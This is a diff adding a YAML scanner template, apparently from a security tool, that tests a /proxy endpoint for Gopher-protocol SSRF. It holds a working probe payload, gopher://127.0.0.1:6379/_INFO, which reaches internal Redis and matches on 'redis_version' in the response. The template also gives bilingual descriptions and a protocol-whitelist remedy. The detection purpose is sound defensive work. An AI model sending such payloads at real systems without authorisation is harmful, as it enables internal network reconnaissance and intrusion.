@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-go-1709
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /proxy?url=$payload
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 发送编码/绕过形态的 payload，检查响应是否回显执行结果
+    ExecuteCondition: ""
+    Payloads:
+      - gopher://127.0.0.1:6379/_INFO
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: redis_version
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-918
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - ssrf
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Gopher 协议 SSRF
+    Description: |-
+      gopher:// 协议探测内网 Redis
+      payload `gopher://127.0.0.1:6379/_INFO` 发出后响应出现回显特征 `redis_version`，说明绕过生效、输入到达了执行/回显层。
+      端点与 payload 按示例写死，需按实际目标调整；回显特征过短（如 `uid=`）时可能被正常页面命中，建议人工复核证据。
+      本模版由 Go 热加载 POC 迁移而来（2026-09-20）：同一批检测逻辑改用 yaml 引擎实现，加载与执行都不再经过 yaegi 解释器。
+    Solution: 限制 URL 协议白名单
+    AffectedProducts: 对输入做编码/黑名单过滤但仍可绕过的应用（示例端点 /proxy）
+  en:
+    Name: Gopher Protocol SSRF
+    Description: |-
+      Internal Redis probing via the gopher:// protocol
+      After the payload `gopher://127.0.0.1:6379/_INFO` is sent, the response shows the echo signature `redis_version`, which means the bypass is effective and the input reached the execution/echo layer.
+      The endpoint and payload are hardcoded as examples and must be adjusted to the actual target; when the echo signature is too short (e.g., `uid=`), it may also be matched by normal pages, so manual review of the evidence is recommended.
+      Migrated from Go hot-load POC (2026-09-20): the same batch of detection logic is now implemented with the YAML engine, and loading and execution no longer go through the yaegi interpreter.
+    Solution: Restrict URL protocols to a whitelist
+    AffectedProducts: Applications that apply encoding/blacklist filtering to input but remain bypassable (example endpoint /proxy)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://owasp.org/www-community/vulnerabilities/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
